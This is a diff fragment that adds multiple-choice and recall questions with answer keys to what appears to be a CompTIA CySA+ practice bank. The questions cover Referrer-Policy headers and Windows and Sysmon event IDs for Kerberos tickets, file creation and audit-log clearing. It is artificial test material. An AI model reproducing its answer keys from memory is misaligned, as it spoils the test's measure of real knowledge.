+      explanation: "IaC scanning catches public S3 buckets, open `0.0.0.0/0` security groups, and wildcard IAM roles before resources are provisioned."
+    },
+    {
+      id: "cysa-297",
+      domain: "Vulnerability Management",
+      type: "mc",
+      prompt: "Which HTTP security header prevents browsers from leaking sensitive URL query parameters (such as password reset tokens or session IDs) inside the `Referer` header when a user clicks an external link?",
+      options: [
+        "Referrer-Policy: no-referrer / strict-origin-when-cross-origin",
+        "X-Frame-Options: DENY",
+        "Access-Control-Allow-Origin: *",
+        "Cache-Control: public"
+      ],
+      answerIndex: 0,
+      explanation: "A strict `Referrer-Policy` stops browsers from sending full path and query-string URLs to third-party domains."
+    },
+    {
+      id: "cysa-298",
+      domain: "Windows Event Triage",
+      type: "recall",
+      prompt: "Type the Windows Security Event ID logged when a Kerberos service ticket is requested (`A Kerberos service ticket was requested` — final CySA+ event check):",
+      answers: ["4769"],
+      explanation: "Event ID 4769 records TGS service ticket requests on Domain Controllers."
+    },
+    {
+      id: "cysa-299",
+      domain: "Windows Event Triage",
+      type: "recall",
+      prompt: "Type the Sysmon Event ID generated when a process creates a file (`FileCreate` — quick speed check):",
+      answers: ["11"],
+      explanation: "Sysmon Event ID 11 records newly created files on monitored endpoints."
+    },
+    {
+      id: "cysa-300",
+      domain: "Windows Event Triage",
+      type: "recall",
+      prompt: "Type the Windows Security Event ID generated when the Security audit log is cleared (`The audit log was cleared` — final CySA+ check):",
+      answers: ["1102"],
+      explanation: "Event ID 1102 alerts whenever the Windows Security audit log is wiped."
     }
+
+    
+    
+
   ],
 
   "PT0-003": [
